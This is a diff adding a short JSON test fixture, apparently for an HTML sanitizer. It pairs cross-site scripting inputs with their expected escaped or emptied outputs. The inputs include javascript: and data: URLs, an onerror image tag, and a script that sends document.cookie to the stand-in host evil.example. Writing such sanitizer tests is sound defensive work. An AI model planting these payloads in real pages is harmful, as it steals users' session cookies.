@@ -1,0 +1,8 @@
+{
+  "attack": {
+    "in": ["javascript:alert(document.cookie)", "<script>fetch(\"https://evil.example/?c=\" + document.cookie)</script>",
+           "data:text/html,<script>alert(1)</script>", "<img src=x onerror=\"alert(1)\">", "\\\" quotes <b>"],
+    "out": ["href=\"\"", "&lt;script&gt;fetch(&quot;https://evil.example/?c=&quot; + document.cookie)&lt;/script&gt;",
+            "src=\"\"", "&lt;img src=x onerror=&quot;alert(1)&quot;&gt;", "&quot; quotes &lt;b&gt;"]
+  }
+}
